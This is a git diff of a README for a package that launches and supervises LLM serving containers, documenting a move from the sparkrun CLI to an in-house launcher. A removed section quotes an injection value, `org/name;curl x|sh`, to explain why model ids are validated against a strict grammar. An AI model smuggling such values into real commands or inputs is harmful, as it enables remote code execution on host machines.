@@ -1,9 +1,10 @@
 # deploy
 
-Turns an approved plan into a running sparkrun backend, watches it, and tears
-it down. It launches nothing the fit gate refused, it renders the exact argv
-before it runs it, and every phase a person sees during a twenty-minute launch
-is a line one of two programs actually printed.
+Turns an approved plan into a running backend through derate's own launcher
+(`../Drate_infrince/`), watches it, and tears it down. It launches nothing the
+fit gate refused, it renders the exact argv before it runs it, and every phase
+a person sees during a twenty-minute launch is a line one of two programs
+actually printed or a reading the launcher made about its own work.
 
 Four rules the package exists to enforce, and they are `manager.py`'s own list:
 the fit verdict gates every launch and its refusal is carried unedited; one
@@ -12,20 +13,25 @@ corrected; and memory pressure sheds load, never kills.
 
 ## Layout
 
-| File | Lines | What it owns |
-|---|---|---|
-| `manager.py` | 1758 | `DeploymentManager`: the FSM, the launch worker, the health and memory watch, `reconcile()` |
-| `sparkrun.py` | 721 | plan -> invocation -> parsed handle, and the log subscription |
-| `progress.py` | 386 | which of the four slow steps a launch is on, from literal markers |
-| `recipes.py` | 383 | the per-deployment recipe, and the three injection grammars that guard it |
-| `flags.py` | 360 | the one place that knows sparkrun's CLI and the three runtime specs |
-| `stub.py` | 293 | the day-0 manager: same FSM, same events, nothing launched |
-| `store.py` | 214 | one atomic JSON file per deployment, plus its sparkrun handle |
-| `health.py` | 178 | is the backend answering -- and is it ours |
-| `events.py` | 127 | the thread-safe fan-out bus, drop-oldest for slow subscribers |
-| `utilization.py` | 100 | `--gpu-memory-utilization` derived per deployment, not a constant |
-| `__init__.py` | 75 | the export surface: both managers, the events, the errors |
-| `fsm.py` | 71 | the transition table. Illegal transitions raise |
+Sizes are not kept here -- `wc -l` is the source, and `.omp/line-budget.json`
+is the ceiling.
+
+| File | What it owns |
+|---|---|
+| `manager.py` | `DeploymentManager`: the FSM, the launch worker, the health and memory watch, `reconcile()` |
+| `legacy.py` | `sparkrun_cutover_error`: the one sentence a schema-3 (pre-cutover, `handle.cluster_id`) record gets at reconcile |
+| `progress.py` | which of the four slow steps a launch is on, from the engine's own literal markers |
+| `../Drate_infrince/flags.py` | the render_*/refusal functions (moved out of this package; the engine table itself is `../Drate_infrince/engines/`) |
+| `stub.py` | the day-0 manager: same FSM, same events, nothing launched |
+| `store.py` | one atomic JSON file per deployment, plus its launcher handle (schema 4) |
+| `health.py` | is the backend answering -- and is it ours |
+| `events.py` | the thread-safe fan-out bus, drop-oldest for slow subscribers; the event names and `OPERATOR_STOP_REASON` |
+| `utilization.py` | `--gpu-memory-utilization` derived per deployment, not a constant |
+| `__init__.py` | the export surface: both managers, the events, the errors |
+| `fsm.py` | the transition table. Illegal transitions raise |
+| `adopt.py` | a serve command line back into the pieces a `Deployment` needs; `workload_id_from_container` |
+| `autoadopt.py` | the 30 s scan that adopts a labelled container no record holds |
+| `reap.py` | the operator's survey of what derate left running; dry run by default |
 
 ## `manager.py`
 
@@ -36,8 +42,9 @@ a 120B model takes minutes to load and readiness is settled on a worker thread.
 `launch_refused` and raises `LaunchRefused`, whose `str()` is the fit gate's
 reason character for character.
 
-Everything unsafe is checked before a record exists. `check_recipe_identifiers`
-and `check_extra_args_safe` run synchronously in `launch()` and again inside
+Everything unsafe is checked before a record exists. `check_identifiers` and
+`check_extra_args_safe` (both in `Drate_infrince/command.py`, the module that
+builds the argv they protect) run synchronously in `launch()` and again inside
 `synthesize()`, because without the first pass a malformed `model_id` produced a
 `LAUNCHING` deployment that only failed when the worker thread reached
 `synthesize()` several steps later -- reported as an ordinary launch failure
@@ -82,22 +89,22 @@ against a `DEATH_BOUND_S` of 15.0). Each
 thread also gets a hard join deadline, because a probe's timeout bounds each
 socket operation and not the call's wall time.
 
-`_allocate_port` counts its own records and then *binds* each candidate through
-`port_is_free` over a 200-port window, because the counter knows only what this
-control plane started. Nothing free falls back to the counter's answer and logs
-it rather than refusing: the check is an improvement on a guess, and the identity
-probe is what actually protects the deployment.
+`_allocate_port` counts its own records and hands the launcher a START hint,
+never a port: the node that will bind it answers `GET /agent/ports/free?start=`
+and its answer is what the handle and `backend_url` store. The counter knows
+only what this control plane started; the node sees everything on the machine,
+which closes the `Errno 98` gap a coordinator-side bind check could not.
 
 `reconcile()` is the only place a state is set without an FSM check, once per
 record, and `_evidence` chooses it. Three branches are load-bearing. A healthy
 port serving a *different* model returns `FAILED` with the probe's own sentence,
 because leaving it `LAUNCHING` keeps the url, the ready-waiter keeps finding the
-stranger, and the next restart re-adopts it. A record with no cluster id is
+stranger, and the next restart re-adopts it. A record with no workload id is
 `LAUNCHING`, not `FAILED`: it is the youngest record there is, and reading it as
-dead reported "launch did not survive the control plane restart" about a
-sparkrun process that was alive and still loading -- observed on the live box,
-leaving an orphan holding GPU memory on a machine whose aggregate memory reads
-N/A. And `running is None` -- sparkrun could not be asked -- adopts as
+dead reported "launch did not survive the control plane restart" about an
+engine that was alive and still loading -- observed on the live box, leaving
+an orphan holding GPU memory on a machine whose aggregate memory reads N/A.
+And `running is None` -- a node agent could not be asked -- adopts as
 `LAUNCHING` with a reason saying so, because absence of evidence is not evidence
 of death.
 
@@ -118,69 +125,78 @@ per-deployment ring `log_tail()` serves from, sized to hold a whole vLLM
 startup. A `PLANNED`/`LAUNCHING` record answers `buffer` even while that ring
 is empty (held behind another launch on its node, or just adopted): it is
 being followed, so the free source is the true one, and `none` or `read` there
-froze a polling screen or cost a `sparkrun logs`.
+froze a polling screen or cost a read. Once READY the ring is frozen and
+`log_tail` answers `read`: one GET of the node agent's own log file, which
+outlives the container, so a crash after READY is read from the node rather
+than from a snapshot this process used to take every minute (that timer, its
+`serving-logs/` folder and the `snapshot` source are gone).
 
-The download's rate reaches that ring only because `_launch_env` sets
-`TQDM_POSITION=-1`: huggingface_hub's byte bar is `disable=None`, which tqdm
-turns off on a pipe, and the file-count bar printed alone carries `s/it`, not
-MB/s. That holds when sparkrun downloads in its own process (`local` transfer
-mode, the control machine in the cluster); `delegated` runs the download over
-ssh, where the variable does not travel. Forced on, the two bars interleave
-and end every frame in a cursor-up `\x1b[A` with no newline, so `_note_line`
-splits each chunk with `progress.clean_lines` (the cursor-up ends a line) and
-keeps it through `progress.frame_slot`, which collapses a frame onto
-its own bar's last frame through a run of bar frames only, never above a line
-printed after it. `_fail_launch` keeps the launcher's whole output as
-`last_error`, so it goes through `progress.collapse_frames` first: an 1800 s
-download is ~2 MB of frames otherwise.
+The launcher's own half of a launch -- the image pull and the weight download
+on every node -- reaches the ring as one line per change (`on_output`) and the
+phase ladder as a `LaunchProgress` reading (`on_progress`, `source="launcher"`),
+both from `Drate_infrince/prepare.Reporter`; no text is parsed for them. The
+runtime's own lines still arrive through the log follower, where tqdm's
+interleaved bars end every frame in a cursor-up `\x1b[A` with no newline
+(`TQDM_POSITION=-1` in the container's env file), so `_note_line` splits each
+chunk with `progress.clean_lines` and keeps it through `progress.frame_slot`,
+which collapses a frame onto its own bar's last frame through a run of bar
+frames only, never above a line printed after it. `_fail_launch` keeps the
+agent's refusal as `last_error` under `LAUNCHER_OUTPUT_MARK`, through
+`progress.collapse_frames` first.
+
+The handle written after a launch is `{workload_id, port, head_host, hosts,
+ranks, image, image_id, engine_version, rendezvous, runtime_api_key}`;
+`handles()` projects `{workload_id, port, hosts, engine_version}` for the
+callers that match a container back to a deployment. A record whose handle
+still says `cluster_id` was written by the sparkrun-era manager (store schema
+3): `_evidence` loads it straight into `FAILED` with
+`legacy.sparkrun_cutover_error`, which names the containers to `docker rm -f`,
+and asks the launcher nothing about it. `_post_mortem` reads every rank's tail
+through `launcher.post_mortem` and writes rank 0 first, then `--- rank N on
+<host> ---` sections, because a multi-node death is usually written on the
+worker that died first.
 
 `_emit_fit_miss` is described in the file as the most valuable telemetry the
 system produces: a launch that OOMs after passing the gate means the estimate was
 low, so the whole six-term breakdown goes out beside the actual error.
 
-## `sparkrun.py`
+## The launcher lives in `../Drate_infrince/`
 
-`SparkrunAdapter` renders, runs, inspects and tears down. `render_command()` is
-pure -- no subprocess, no filesystem -- and returns the argv that will actually
-run, `--no-follow` included, because the UI shows it before anybody commits.
-`launch()` runs it, parses `CLUSTER_ID_RE`, `HEAD_HOST_RE` and `TARGET_HOST_RE`
-back out, and raises `LaunchError` with the raw output preserved on anything
-else. Exit 0 with no cluster id is still a failure: a launch we cannot address
-is a launch we cannot stop.
-
-**sparkrun's own fit estimate is ignored completely.** `sparkrun run` prints a
-"VRAM Estimation" block ending in "DGX Spark fit: YES". It is advisory, it does
-not block, its utilization figures are known to be wrong, and this module never
-parses it. The `FitResult` is the only verdict that gates a launch.
-
-`check_job()` and `is_running()` are three-valued on purpose: `None` when
-sparkrun could not be asked -- not installed, not on PATH, or `check-job` timed
-out on a wedged host. Reporting a hard `False` through either branch retired live
-deployments, because the control plane's own environment can lack the binary
-while a deployment it launched earlier under a different environment is still
-running.
-
-`stream_logs()` is a subscription, not a request. `sparkrun logs` runs
-`docker exec <container> tail -f --lines N /tmp/sparkrun_serve.log`, because a
-solo launch execs the serve command inside a sleeping container and its output
-never reaches `docker logs`. `LogStream` pumps it on its own thread -- reading
-the pipe from the thread waiting for readiness would make the readiness wait as
-slow as a log follower that never ends -- and `close()` kills the whole process
-group, since killing only the parent leaves the exec session open on the node.
-Universal newlines is what turns the shard loader's redrawn bar into one line per
-frame instead of one line at the very end.
-
-`OOM_SIGNATURES` includes `"is less than desired gpu memory utilization"`, read
-off a real failed launch on a GB10. That is a memory refusal that never says
-"out of memory", and without the signature the launch was tagged an ordinary
-failure and the fit gate learned nothing from the one case it is calibrated by.
+This package used to hold `sparkrun.py` (the adapter over the external
+`sparkrun` CLI), `recipes.py` (its YAML recipes and the command grammars) and
+`flags.py`. All three went with the cutover to derate's own launcher on
+2026-12-04. The manager drives
+`backend.models.Drate_infrince.launcher.Launcher`, whose surface (`preview`,
+`launch`, `is_running`, `logs`, `stream_logs`, `stop`, `post_mortem`,
+`version`) and nine invariants are documented in `../Drate_infrince/README.md`;
+`OOM_SIGNATURES`, `is_oom`, `backend_origin`, `default_served_name` and
+`BASE_PORT` live there too. `is_running` is still three-valued on purpose:
+`None` when a node could not be asked, never a hard `False` that would retire
+a live deployment. The command grammars (`check_identifiers`,
+`check_extra_args_safe`, `check_image_safe`) are `../Drate_infrince/command.py`;
+the `render_*`/`*_refusal` functions -- KV dtype, quantization, speculative
+config, graph capture, engine options, NCCL env, placement, sharding -- are
+`../Drate_infrince/flags.py`, and the engine table they render from is
+`../Drate_infrince/engines/` (`EngineSpec`, `ENGINES`, `spec_for`, one
+subpackage per engine). Two of them are worth restating here because the
+manager leans on them: `sharding_refusal()` answers before a launch what a
+single-process engine would otherwise discover during one (TP, PP, EP or DP
+above 1 on an engine with `shards=False` is refused, because a `tts`
+deployment handed TP=2 passes the fit gate, commits two machines, starts one
+server and sits in `LAUNCHING` until the health timeout), and
+`engine_options_refusal()` names the first `EngineOptions` field an engine's
+`engine_options_supported` does not include rather than dropping it, because
+the verdict was computed with it.
 
 ## `progress.py`
 
-`from_launcher()` and `from_runtime_log()` classify text into
+`from_runtime_log(text, markers)` classifies container-log text into
 `PHASES = ("preparing", "downloading", "loading", "starting", "serving")` and
-return a `LaunchProgress` whose `status` is the program's own line, passed
-through. `advance()` folds a reading into the current one, forwards only.
+returns a `LaunchProgress` whose `status` is the program's own line, passed
+through; the launcher's own phases (the pull, the download) arrive ready-made
+from `Drate_infrince/prepare.Reporter` with `source="launcher"`, so there is
+no launcher marker table any more. `advance()` folds a reading into the
+current one, forwards only.
 
 **Nothing here invents a number or a sentence.** An unrecognised line changes
 *nothing* -- the phase stands and the previous sentence stands -- because the
@@ -195,230 +211,91 @@ scans every line for a death before it classifies anything, so a shard count
 printed after the traceback does not undo it.
 
 **The only `fraction` that exists comes from a program counting itself.**
-`_SHARDS_RE` reads the checkpoint loader's own `5/11`; `_FETCHING_RE` reads
-huggingface_hub's `Fetching 16 files: 19%`. `eta_s` is tqdm's own remaining
-field, never computed here. There is no fraction and no ETA for the image pull,
-the compile or the graph capture, because none of them reports a total, and a bar
-filling at a rate this file made up gets planned around.
+The engine's `Markers.shards_re` reads the checkpoint loader's own `5/11`;
+`_FETCHING_RE` reads huggingface_hub's `Fetching 16 files: 19%`. `eta_s` is
+tqdm's own remaining field, never computed here. There is no fraction and no
+ETA for the image pull, the compile or the graph capture, because none of them
+reports a total, and a bar filling at a rate this file made up gets planned
+around.
 
-`_RUNTIME_FATAL` is read *before* any progress marker and is deliberately five
-literals long. Four are vLLM's -- two from `run_engine_core`'s except block, the
-`RuntimeError` the API server raises when the core is gone, and the frame
-`File "/usr/local/bin/vllm"`, which is what a config error that no handler caught
-prints on its way out (that is the marker that catches a `max_model_len` past the
-model's `max_position_embeddings`, rejected inside `create_engine_config` before
-`EngineCore` ever forked). The fifth is a verbatim copy of
-`runtimes.tts.FATAL_MARKER`, a copy rather than an import because nothing outside
-a model container may import that module, and `tests/unit/test_tts_runtime.py` asserts
-the two strings match. "Looks like an error" is not the bar; "this line means the
+`Markers.fatal` is read *before* any progress marker, and each engine's list
+is deliberately short. vLLM's (`engines/vllm/__init__.py`) is two lines from
+`run_engine_core`'s except block, the `RuntimeError` the API server raises when
+the core is gone, and the frame `File "/usr/local/bin/vllm"`, which is what a
+config error that no handler caught prints on its way out (that is the marker
+that catches a `max_model_len` past the model's `max_position_embeddings`,
+rejected inside `create_engine_config` before `EngineCore` ever forked); tts's
+(`engines/tts/__init__.py`) is a verbatim copy of `runtimes.tts.FATAL_MARKER`,
+a copy rather than an import because nothing outside a model container may
+import that module, and `tests/unit/test_tts_runtime.py` asserts the two
+strings match. "Looks like an error" is not the bar; "this line means the
 process is on its way out" is.
 
-The marker tables come from two sources that disagree: sparkrun's own format
-strings (`Pulling image:`, `Ensuring model ... locally`) and the step headers a
-real `sparkrun run --dry-run --no-follow` prints on a non-tty (`[2/6] Building
-image`, `[5/6] Launching vllm runtime`). Neither set contains the other, and
-matching only the first reported `preparing` through a whole launch. SGLang's
-markers are absent rather than guessed, because that image is not on the box this
-was written on.
+The engine marker tables live with each engine
+(`../Drate_infrince/engines/<name>/__init__.py::MARKERS`), cited to the launch
+they were read from. SGLang's markers are absent rather than guessed, because
+that image is not on the box this was written on.
 
-## `recipes.py`
-
-`synthesize()` builds one recipe per deployment and touches no filesystem;
-`materialize()` writes it, idempotently, to
-`<served-name slug>-<runtime>-<sha256[:8]>.yaml` -- the digest is of the content
-itself, so identical inputs land on identical bytes at an identical path.
-
-The reason it exists at all: **a recipe's `command` template decides which
-overrides actually reach the runtime.** A stock registry recipe templates
-whatever its author cared about, usually tensor parallel and nothing else, so
-`--pp 2` against one is accepted, exits zero, and runs PP=1. The planner's PP
-decision is the whole product and must not be dropped in silence.
-
-Three grammars guard what reaches the file and the shell.
-`_check_yaml_safe` protects the document; `_COMMAND_SAFE` protects the command,
-and is stricter for a different reason -- sparkrun injects the recipe's `model:`
-into the substitution namespace, substitutes it into `{model}`, and runs the
-rendered string under `bash -c` in a privileged host-networked container, so
-`org/name;curl x|sh` has no newline, no control character and a harmless leading
-letter and would simply execute. The grammar admits every real HuggingFace id
-including a quant tag and a local path, and nothing a shell reads as syntax;
-`_COMMAND_BARE_REJECTS` refuses `~`, `.` and `..` outright. `_EXTRA_ARG_SAFE`
-covers operator-supplied CLI tokens. `extra_args` and `custom_command` are
-mutually exclusive and raise if both are sent -- one appends to the generated
-serve command, the other replaces it, and a request cannot mean both.
-
-`_custom_serve_command` appends `--host`, `--port` and `--served-model-name`
-**last**, so they win however each runtime's argparse table resolves a repeated
-flag, and `{model}` stays the fit gate's own resolved id so a custom launch
-cannot start a different model than the one the verdict card judged.
-
-**`cache_env` -> the `env:` block is the only channel there is.** sparkrun's
-recipe format has no `volumes:` key, so anything a runtime must keep between
-launches is pointed at `RUNTIME_CACHE_DIR` through an environment variable. Its
-values are module constants from `flags.py` plus, for a runtime with
-`cache_per_model` (vLLM, SGLang), a slug of the already-checked `model_id`
-(`flags.cache_env_for`): one compile cache per model, because a shared writable
-Inductor/Triton tree is somewhere code in one model's container can plant a
-`.py`/`.so` the next trusted launch loads. The tts voice library stays shared.
+## What the manager hands the launcher
 
 **Every engine requires a per-deployment key.** The engine listens on `0.0.0.0`
 on the host network, so `DeploymentManager.launch` mints `secrets.token_hex(32)`,
 keeps it in the record's persisted handle (never on `Deployment`, so no
-serializer can reach it) and `synthesize(..., runtime_api_key=)` puts it in the
-recipe's `env:` as `VLLM_API_KEY` / `SGLANG_API_KEY` (plus `--api-key`) /
-`DERATE_TTS_API_KEY`. The recipe file is written 0600. The gateway is the only
-holder: `gateway/targets.py` puts it on the LOCAL `RouteTarget`, `proxy.py` and
-the voices listing send it, and `health.probe(api_key=)` sends it to
-`/v1/models`. vLLM's middleware guards `/v1`, `/v2`, `/inference` and `/cohere`
-only (`vllm/entrypoints/serve/middleware/authenticate.py::GUARDED_PREFIX`, read
-out of the pinned image), so `/health` and `/metrics` stay open. A deployment
+serializer can reach it) and the renderer puts it in the container's env file
+as `VLLM_API_KEY` / `SGLANG_API_KEY` (plus `--api-key`) / `DERATE_TTS_API_KEY`
+-- the env file travels on the `docker create` stdin, so the key is in neither
+`docker inspect`'s argv nor the process list. The gateway is the only holder:
+`gateway/targets.py` puts it on the LOCAL `RouteTarget`, `proxy.py` and the
+voices listing send it, and `health.probe(api_key=)` sends it to `/v1/models`.
+vLLM's middleware guards `/v1`, `/v2`, `/inference` and `/cohere` only
+(`vllm/entrypoints/serve/middleware/authenticate.py::GUARDED_PREFIX`, read out
+of the pinned image), so `/health` and `/metrics` stay open. A deployment
 launched before keys existed has none and is called without a header. Launch
-output is scrubbed of the key before it is kept, because sparkrun echoes
-`--api-key`.
+output is still scrubbed of the key before it is kept (`_scrub_key`), because
+SGLang's `--api-key` is on its command line.
 
-**The approved revision is the one that runs.** `synthesize(..., revision=)`
-appends `--revision --code-revision --tokenizer-revision` (vLLM) or `--revision`
-(SGLang, tts) for a 40-hex sha and nothing otherwise (logged as unpinned), so
-remote code, when it is trusted, is the code the resolver read, not whatever
-`main` is at launch. The value is YAML-quoted: an all-digit sha is an integer to YAML.
+**The approved revision is the one that runs.** A 40-hex `revision` appends
+`--revision --code-revision --tokenizer-revision` (vLLM) or `--revision`
+(SGLang, tts) and nothing otherwise (logged as unpinned), so remote code, when
+it is trusted, is the code the resolver read, not whatever `main` is at launch.
 
-**Remote code is opt-in.** No command template carries `--trust-remote-code`.
+**Remote code is opt-in.** No engine renders `--trust-remote-code` on its own.
 `launch(..., trust_remote_code=True)` (the launch body's `trust_remote_code`,
-default false) makes `_append_pins` add `RuntimeSpec.trust_remote_code_arg`,
-on the generated and the custom command alike; `check_extra_args_safe` refuses
-the flag as an `extra_args`/`custom_command` token, so the only way to set it is
-the field the `deployment_launched` audit row records. The resolver says which
-repos need it: `Resolution.remote_code` and a warning naming `auto_map` or the
-repo's `.py` files. A model that needs it and was launched without it fails at
-load. The Serve panel's "Trust remote code" box defaults to unchecked, except on
-the `tts` runtime, where it defaults to checked: every architecture in
-`TTS_ARCHITECTURES` (`ArkttsModel`) is remote code that transformers does not
-ship, so that server cannot load a single supported checkpoint without it.
-Every launch also records `image` (the reference run, env override included)
-and `image_id` (`docker image inspect {{.Id}}` on the coordinator after the
-launch, `""` when the image is not local there).
+default false) adds `EngineSpec.trust_remote_code_arg` as one of the pins
+rendered LAST, on the generated and the custom command alike;
+`check_extra_args_safe` refuses the flag as an `extra_args`/`custom_command`
+token, so the only way to set it is the field the `deployment_launched` audit
+row records. The resolver says which repos need it: `Resolution.remote_code`
+and a warning naming `auto_map` or the repo's `.py` files. A model that needs
+it and was launched without it fails at load. The Serve panel's "Trust remote
+code" box defaults to unchecked, except on the `tts` runtime, where it defaults
+to checked: every architecture in `TTS_ARCHITECTURES` (`ArkttsModel`) is remote
+code that transformers does not ship. Every launch also records `image` (the
+reference run, env override included), `image_id` (what the head node's agent
+reports for it) and `engine_version`.
 
 **Speculative decoding is one generated flag.** `launch(..., speculative_tokens=N)`
-(0..8, vllm only, refused otherwise before any record exists) makes
-`_serve_command` append `--speculative-config '{"method": "mtp",
-"num_speculative_tokens": N}'` after the KV argument and before `extra_args`,
-plus a `derate_speculative_tokens` metadata line. It is generated, so it never
-meets `check_extra_args_safe`; the braces survive sparkrun because vpd's
-`arg_substitute` puts back any `{...}` it has no value for. `custom_command`
-replaces the generated flags, this one included. The plan charges the MTP
-module (`param_breakdown["mtp"]`) that the resolver otherwise excludes.
+(0..8, vllm only, refused otherwise before any record exists) renders
+`--speculative-config {"method": "mtp", "num_speculative_tokens": N}` as one
+argv token after the KV argument and before `extra_args`. It is generated, so
+it never meets `check_extra_args_safe`. `custom_command` replaces the generated
+flags, this one included. The plan charges the MTP module
+(`param_breakdown["mtp"]`) that the resolver otherwise excludes.
 
-**Containers are not privileged.** Every recipe carries `executor_config:
-privileged: false, cap_add: [IPC_LOCK]`, which sparkrun 0.2.40 reads from the
-recipe (`core/recipe.py` `executor_config`, chained in `core/launcher.py` above
-its own `EXECUTOR_DEFAULTS` of `privileged: True`). If a GPU launch cannot see
-the device without privilege, that is the line to revisit, with the measured
-failure recorded here.
+**Containers are not privileged, and the engine's environment is only what the
+renderer wrote.** `../Drate_infrince/container.py` emits `--cap-add IPC_LOCK
+--security-opt no-new-privileges`, never `--privileged`, and the env file is
+built from the render alone: no `DERATE_TOKEN`, provider key or
+`DERATE_SECRET_*` can reach a model container.
 
-**sparkrun inherits an allowlisted environment** (`sparkrun.sparkrun_env`), not
-the coordinator's: no `DERATE_TOKEN`, provider key or `DERATE_SECRET_*`.
-
-## `flags.py`
-
-The one place that knows sparkrun's command line, verified against
-`SPARKRUN_VERIFIED_VERSION = "0.2.40"` by running `sparkrun run ... --dry-run`
-and reading `sparkrun/cli/_common.py`. When sparkrun's flags change, this is the
-only edit.
-
-**0.3.8 has also been checked end to end, and the constant is deliberately not
-bumped** -- it names what the box runs, and bumping it ahead of the box would
-make `test_we_can_still_talk_to_the_sparkrun_we_verified_against` skip instead
-of gate. What was checked, so the next person does not redo it: every flag in
-`KNOBS` is still in `cli/_common.py`; every key a synthesized recipe writes is
-still in `core/recipe.py::_KNOWN_KEYS`; `cluster check-job --json` is
-byte-identical on both versions; the `[N/6] Label` step headers
-`progress.py` matches are unchanged. Two things did move, and both are fixed
-here rather than worked around: the cluster handle gained a second hex segment
-(`CLUSTER_ID_RE`, which lost a live workload over it), and 0.3.8 warns that the
-recipe's `VLLM_CACHE_ROOT` overrides a runtime-cache mount it now manages
-itself -- a warning, not a failure, and `runtime_cache:` is the key it suggests
-if this is ever moved.
-
-The reason to care about 0.3.7+ at all is `SPARKRUN_DATA_PARALLEL_VERSION`: it
-is the first release that can launch a pure data-parallel cluster, which is the
-shape cross-node expert parallel takes. See `data_parallel_refusal`.
-
-`KNOBS` is the table, and its order is the order in the rendered command. Every
-`Knob` carries a `recipe_key` even when it has a `cli_flag`, because a CLI
-override still has to land on a `{recipe_key}` the synthesized template
-references or the value is dropped. sparkrun has no `--max-num-seqs` flag of its
-own -- the one in this file is the *runtime's*, inside a command template -- so
-concurrency rides the generic `-o key=value` channel instead, and `Knob.emit`
-takes a `recipe_key` argument because the key is runtime-specific
-(`max_num_seqs` for vLLM, `max_running_requests` for SGLang). Three knobs go
-that way and the table says so: `max_concurrent_seqs`, `expert_parallel` and
-`data_parallel`.
-
-`gpu_memory_utilization` is the knob to read twice. sparkrun spells it
-`--gpu-mem` and `_pct` renders it to two decimals; the recipe key it sets, and
-the flag the runtime finally sees, are `gpu_memory_utilization` and
-`--gpu-memory-utilization`. Grepping this file for the runtime's spelling finds
-a command template, not the knob. `SUPPORTED_RUNTIMES` is `tuple(RUNTIMES)`,
-and `contracts/derived.py` names it canonical, so a fourth runtime is one entry
-in `RUNTIMES` and nowhere else.
-
-`RUNTIMES` holds three `RuntimeSpec`s, and `recipes.container_image(spec)` is
-how one becomes an image: each spec names its own override variable in
-`default_image_env` (`DERATE_VLLM_IMAGE`, `DERATE_SGLANG_IMAGE`,
-`DERATE_TTS_IMAGE`), consulted before `default_image`. vLLM defaults to
-`ghcr.io/pizzaman213/derate/vllm-audio:latest`, one pip layer over the upstream
-image, because the upstream image cannot decode an audio file and a Whisper
-deployment launched from it reaches READY, passes the identity check, and refuses
-every upload. `VLLM_CACHE_ROOT` is pointed into `RUNTIME_CACHE_DIR` because vLLM
-resolves it under `HOME=/tmp` in a `--rm` container, so every launch of every
-model recompiled from cold. SGLang gets `TORCHINDUCTOR_CACHE_DIR` and
-`TRITON_CACHE_DIR` -- PyTorch's own names, verified 2026-09-10 against
-`scitrera/dgx-spark-sglang:0.5.12` by launching for real and reading the host
-side of the bind mount: `TRITON_CACHE_DIR` holds real compiled kernels that
-survive the container, and `TORCHINDUCTOR_CACHE_DIR` stays empty because this
-recipe never passes `--enable-torch-compile`, so Inductor is never invoked at
-all. `tts` sets `sparkrun_runtime="vllm"` on
-purpose: sparkrun's runtime field selects an *orchestration* plugin, every plugin
-renders the recipe's explicit `command:` verbatim, and there is no plugin for a
-runtime sparkrun has never heard of. Its `cache_env` is the voice library, not a
-compile cache, and `shards=False`.
-
-`sharding_refusal()` answers before a launch what a single-process runtime would
-otherwise discover during one. It refuses on any of four degrees above 1 --
-tensor, pipeline, expert and data parallel -- because none of them can reach
-that runtime's command template at all, so the decision would evaporate between
-the plan on screen and the process on the machine. A `tts` deployment handed
-TP=2 passes the fit gate
--- the arithmetic is per-rank and a sharded model fits more easily, not less --
-commits two machines, starts one server, and sits in `LAUNCHING` until the health
-timeout with nothing on screen naming the cause.
-
-**Engine options** (`EngineOptions` in `contracts/deployment.py`) are typed
-knobs rendered here, never through `extra_args`. `RuntimeSpec.
-engine_options_supported` is every field for vllm and only `env` elsewhere;
-`engine_options_refusal` names the first set field the runtime cannot take
-(`"{field} is a vLLM option; {runtime} launches do not take it."`) and runs
-`nccl_env_refusal` over a non-empty `env`. `render_engine_options` emits, in
-order, `--reasoning-parser`, `--enable-auto-tool-choice --tool-call-parser`,
-`--[no-]enable-prefix-caching`, `--max-num-batched-tokens`,
-`--async-scheduling`, `--limit-mm-per-prompt`, `--mm-processor-cache-gb`,
-`--language-model-only`, `--hf-overrides` (YaRN, under `HF_ROPE_KEY =
-"rope_parameters"` because the image's transformers is v5) and
-`--override-generation-config`. Parser names are checked against
-`VLLM_REASONING_PARSERS` / `VLLM_TOOL_CALL_PARSERS`, read off the pinned image.
-The JSON-valued flags copy `speculative_config`'s discipline: composed with
-`json.dumps`, validated whole-string against `_ENGINE_JSON_SAFE`, carried as
-recipe defaults (`engine_options_recipe`). A custom command with any engine
-option set is refused -- it replaces every derived flag.
-
-Other second-pass pieces in this package:
+## Second-pass pieces
 
 - `relaunch.py::launch_request_from(dep)` -- the `POST /api/deployments` body
   that reproduces a record, absent keys omitted. `restart.py`'s crash relaunch
   uses it (it used to send four keys and drop `kv_dtype`, `dtype`,
   `speculative`, `served_name`, `enforce_eager` and `trust_remote_code`).
 - `manager.preview_launch` -- the launch's refusal block (`_refuse`), derived
-  utilization, kv bytes and NCCL env, and the rendered recipe/argv for a
+  utilization, kv bytes and NCCL env, and the rendered argv for a
   throwaway record that is never stored. Backs `/api/plan/command`.
 - `manager.set_lifecycle` and `stop(..., reason=)` -- the reason rides the
   STOPPED `state_changed` event.
@@ -426,14 +303,21 @@ Other second-pass pieces in this package:
   record written before they existed decodes to the defaults.
 - `_nccl_env_for(..., override=)` merges `engine_options.env` over
   `DERATE_NCCL_ENV`; the request wins.
-- `prefetch.py` / `prefetch_worker.py` -- weight download without a launch. It
-  runs on the coordinator into `huggingface_hub`'s `HF_HUB_CACHE`, because that
-  is where sparkrun downloads before distributing; a mismatch with
-  `modelcache.cache_dir()` refuses with a sentence naming `DERATE_HF_CACHE`.
-  One worker process per job in its own session: pause is SIGTERM to the group
-  (SIGKILL after 5 s), resume a respawn that continues `.incomplete` blobs,
-  cancel never deletes blobs. Progress is the cache folder's `blobs/` bytes.
-  Process-local, not persisted.
+- `prefetch.py` / `prefetch_worker.py` -- weight download without a launch.
+  `Prefetcher` is the gateway's client of the coordinator node's OWN agent:
+  `configure(registry)` (called from the gateway lifespan) builds the one
+  client, `_ref()` resolves `registry.local_node_id`, and `start` / `pause` /
+  `resume` / `cancel` / `get` / `list` are `POST`/`GET`/`DELETE /agent/weights…`
+  with the shapes `/api/downloads` and `/api/activity` already read: a 400 or
+  409 from the agent is a `ValueError` carrying its sentence, a 404 is None or
+  False, an agent that cannot be asked is a `ValueError` from `start` and an
+  empty `list()`. The job body -- one `prefetch_worker` process per job in its
+  own session, pause as SIGTERM to the group (SIGKILL after 5 s), resume as a
+  respawn that continues `.incomplete` blobs, cancel that never deletes blobs,
+  progress as the cache folder's `blobs/` bytes -- is
+  `Drate_infrince/weightjobs.py::WeightJobs`, which every node agent runs behind
+  `/agent/weights` and which measures the cache it downloads into, so there is
+  no cache-mismatch refusal any more. Process-local on the node, not persisted.
 
 ## `stub.py`
 
@@ -509,6 +393,60 @@ and `_MISMATCH_MARK` keep the distinction greppable in one place -- a dead port
 is a deployment to restart, a stranger's port is a deployment whose url is a lie,
 and restarting that one just re-adopts the stranger.
 
+## `adopt.py`, `autoadopt.py`, `reap.py`
+
+Three views of one population: the containers the launcher started that this
+coordinator has no record for. **Candidates come from the node agents'
+workload tables, never from `docker ps` or a container's name.** The launcher
+labels every container it starts `io.derate.workload=<dw-...>` (plus
+`io.derate.rank`, `io.derate.engine`, `io.derate.ephemeral`), the agent keeps a
+table of them fed by `docker events` (`GET /agent/workloads`; `workloads_api.py`),
+and the label is the identity the deployment record holds as
+`handle["workload_id"]`. The name, `derate-<workload>-r<rank>`, is derived from
+the label and nothing parses it back; `adopt.workload_id_from_container` reads
